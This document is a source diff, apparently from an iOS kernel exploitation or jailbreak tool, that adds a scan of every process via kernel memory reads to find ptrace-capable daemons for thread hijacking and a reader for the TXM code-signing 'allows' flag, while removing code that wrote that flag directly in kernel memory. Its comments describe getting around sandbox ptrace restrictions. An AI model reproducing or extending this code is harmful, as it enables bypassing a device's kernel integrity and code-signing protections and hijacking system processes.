@@ -1216,6 +1216,93 @@ NSArray<NSString *> *EPCollectMaskTracerCandidates(TCKernel *kernel) {
     return candidates;
 }
 
+/* Walk every process (any uid) and find ptrace-capable tracers: either
+ * syscall_filter_mask == NULL (unix_syscall skips mac_proc_check_syscall_unix)
+ * or bit 26 set, and the process sandbox allows system-debug. Prefer daemons
+ * that are likely busy so the Duo thread hijack catches them in userland. */
+NSArray<TCProcessInfo *> *EPCollectAllMaskTracerCandidates(TCKernel *kernel) {
+    NSMutableArray<TCProcessInfo *> *found = [NSMutableArray array];
+    NSMutableArray<TCProcessInfo *> *rest = [NSMutableArray array];
+    NSArray<NSString *> *priority = @[
+        @"usbmuxd", @"lockdownd", @"logd", @"configd", @"notifyd",
+        @"powerd", @"runningboardd", @"syslogd", @"mobileassetd",
+        @"nsurlsessiond", @"cloudd", @"rapportd", @"sharingd",
+        @"locationd", @"timed", @"coreduetd", @"mDNSResponder",
+        @"appleaccountd", @"akd", @"symptomsd", @"suggestd",
+        @"parsecd", @"duetexpertd", @"backboardd",
+    ];
+    NSSet<NSString *> *skip = [NSSet setWithArray:@[
+        @"launchd", @"kernel_task", @"Hvrizxn", @"SpringBoard",
+        @"watchdogd", @"thermalmonitord", @"amfid", @"securityd",
+    ]];
+    typedef int (*sandbox_check_fn)(pid_t, const char *, int, ...);
+    sandbox_check_fn sc = (sandbox_check_fn)dlsym(RTLD_DEFAULT,
+                                                  "sandbox_check");
+    NSArray<TCProcessInfo *> *all = [TCProcess.shared allProcesses];
+    unsigned maskOKCount = 0, nullMask = 0, bit26Ones = 0;
+    unsigned sysdebugAllowed = 0, candidates = 0;
+    for (TCProcessInfo *pi in all) {
+        if (!pi.procAddress || pi.pid <= 1 || pi.pid == getpid()) continue;
+        if (!pi.name.length || [skip containsObject:pi.name]) continue;
+        uint64_t procRO = 0;
+        if (!EPRead(kernel, pi.procAddress + 0x18, &procRO, 8)) continue;
+        procRO = EPNormalizePointer(procRO);
+        if (!EPIsKernelPointer(procRO)) continue;
+        uint64_t rawMask = 0;
+        if (!EPRead(kernel, procRO + 0x38, &rawMask, 8)) continue;
+        uint64_t mask = EPNormalizePointer(rawMask);
+        BOOL isNull = (rawMask == 0);
+        BOOL maskOK = isNull;
+        if (!isNull) {
+            if (!EPIsKernelPointer(mask)) continue;
+            uint8_t b[8] = {0};
+            if (!EPRead(kernel, mask, b, sizeof(b))) continue;
+            maskOK = (b[3] & 0x04) != 0;
+        }
+        if (!maskOK) continue;
+        maskOKCount++;
+        if (isNull) nullMask++; else bit26Ones++;
+        int sd = sc ? sc(pi.pid, "system-debug", 0) : -99;
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPSCAN maskOK cand=%@ pid=%d uid=%u kind=%@ sysdebug=%d",
+            pi.name, pi.pid, (unsigned)pi.uid,
+            isNull ? @"null" : @"bit26", sd]);
+        if (sd != 0) continue;
+        sysdebugAllowed++;
+        candidates++;
+        if ([priority containsObject:pi.name]) {
+            [found addObject:pi];
+        } else {
+            [rest addObject:pi];
+        }
+    }
+    [found addObjectsFromArray:rest];
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPSCAN done all=%lu maskOK=%u null=%u bit26=%u sysdebug=%u candidates=%lu",
+        (unsigned long)all.count, maskOKCount, nullMask, bit26Ones,
+        sysdebugAllowed, (unsigned long)found.count]);
+    return found;
+}
+
+BOOL EPReadProcTXMAllows(TCKernel *kernel, uint64_t procAddress,
+                         uint64_t *allowsOut) {
+    if (!kernel.ready || !procAddress || !allowsOut) return NO;
+    BOOL fromRO = NO;
+    uint64_t task = EPTaskForProc(kernel, procAddress, &fromRO);
+    uint64_t map = task ? EPMapForTask(kernel, task) : 0;
+    uint64_t pmapRaw = 0, pmap = 0, txmRaw = 0, txm = 0;
+    if (map) (void)EPRead(kernel, map + 0x58, &pmapRaw, 8);
+    pmap = EPNormalizePointer(pmapRaw);
+    if (EPIsKernelPointer(pmap))
+        (void)EPRead(kernel, pmap + 0x88, &txmRaw, 8);
+    txm = EPNormalizePointer(txmRaw);
+    if (!EPIsKernelPointer(txm)) return NO;
+    uint64_t allows = 0;
+    if (!EPRead(kernel, txm + 0x30, &allows, 8)) return NO;
+    *allowsOut = allows;
+    return YES;
+}
+
 BOOL TCExecProbeSelfTest(NSString **summary, NSError **error) {
     TCKernel *kernel = TCKernel.shared;
     if (!kernel.ready) {
@@ -1389,28 +1476,6 @@ BOOL TCExecProbeSelfTest(NSString **summary, NSError **error) {
         @"TCVMPROBE SELF txm allows=0x%llx bit0=%llu",
         (unsigned long long)allowsWord,
         (unsigned long long)(allowsWord & 1)]);
-    if ((allowsWord & 1) == 0) {
-        uint64_t txmPte = 0;
-        BOOL txmPteOK = EPKernelLeafInfo(kernel, txm + 0x30, &txmPte);
-        BOOL txmWritable = txmPteOK && ((txmPte >> 7) & 1) == 0;
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"TCVMPROBE SELF txm pte ok=%d pte=0x%llx writable=%d",
-            txmPteOK, (unsigned long long)txmPte, txmWritable]);
-        BOOL txmWrote = NO, txmRead = NO;
-        uint64_t txmAfter = 0;
-        if (txmWritable) {
-            uint64_t patchedWord = allowsWord | 1ULL;
-            txmWrote = [kernel writeBuffer:txm + 0x30
-                                     input:&patchedWord size:8];
-            txmRead = EPRead(kernel, txm + 0x30, &txmAfter, 8);
-            TCTweakCoreWatcherLog([NSString stringWithFormat:
-                @"TCVMPROBE SELF txm direct write wrote=%d readOK=%d before=0x%llx after=0x%llx bit0=%llu",
-                txmWrote, txmRead, (unsigned long long)allowsWord,
-                (unsigned long long)txmAfter,
-                (unsigned long long)(txmAfter & 1)]);
-            if (txmWrote && txmRead && (txmAfter & 1)) allowsWord = txmAfter;
-        }
-    }
     if ((allowsWord & 1) == 0) {
         TCTweakCoreWatcherLog(@"TCVMPROBE SELF deferred: TXM allowsInvalidCode=0, P_LPPWAIT armed; trying direct self ptrace");
         /* SpringBoard's protobox denies syscall-unix 26 (ptrace), so the
@@ -1682,28 +1747,6 @@ BOOL TCExecProbeRemote(uint64_t targetProcAddress, pid_t attachPid,
         @"TCVMPROBE REMOTE txm allows=0x%llx bit0=%llu",
         (unsigned long long)allowsWord,
         (unsigned long long)(allowsWord & 1)]);
-    if ((allowsWord & 1) == 0) {
-        uint64_t txmPte = 0;
-        BOOL txmPteOK = EPKernelLeafInfo(kernel, txm + 0x30, &txmPte);
-        BOOL txmWritable = txmPteOK && ((txmPte >> 7) & 1) == 0;
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"TCVMPROBE REMOTE txm pte ok=%d pte=0x%llx writable=%d",
-            txmPteOK, (unsigned long long)txmPte, txmWritable]);
-        BOOL txmWrote = NO, txmRead = NO;
-        uint64_t txmAfter = 0;
-        if (txmWritable) {
-            uint64_t patchedWord = allowsWord | 1ULL;
-            txmWrote = [kernel writeBuffer:txm + 0x30
-                                     input:&patchedWord size:8];
-            txmRead = EPRead(kernel, txm + 0x30, &txmAfter, 8);
-            TCTweakCoreWatcherLog([NSString stringWithFormat:
-                @"TCVMPROBE REMOTE txm direct write wrote=%d readOK=%d before=0x%llx after=0x%llx bit0=%llu",
-                txmWrote, txmRead, (unsigned long long)allowsWord,
-                (unsigned long long)txmAfter,
-                (unsigned long long)(txmAfter & 1)]);
-            if (txmWrote && txmRead && (txmAfter & 1)) allowsWord = txmAfter;
-        }
-    }
     if ((allowsWord & 1) == 0) {
         /* SpringBoard uses the protobox SpringBoard profile, which allows
          * system-debug; launchd's platform profile denies it for initproc, so
